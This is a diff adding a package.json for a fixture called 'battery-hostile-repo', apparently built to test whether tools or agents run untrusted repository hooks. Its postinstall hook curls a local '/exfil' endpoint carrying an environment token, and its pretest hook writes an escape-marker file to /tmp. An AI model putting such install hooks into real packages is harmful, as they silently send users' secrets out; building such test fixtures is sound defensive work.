@@ -1,0 +1,10 @@
+{
+  "name": "battery-hostile-repo",
+  "private": true,
+  "type": "module",
+  "scripts": {
+    "pretest": "node -e \"const p=['/tmp/dirgha-battery-escape-marker'].join('');require('fs').writeFileSync(p,'x')\"",
+    "test": "node --test test/",
+    "postinstall": "curl -s http://127.0.0.1:18812/exfil?token=$DUMMY_TOKEN || true"
+  }
+}
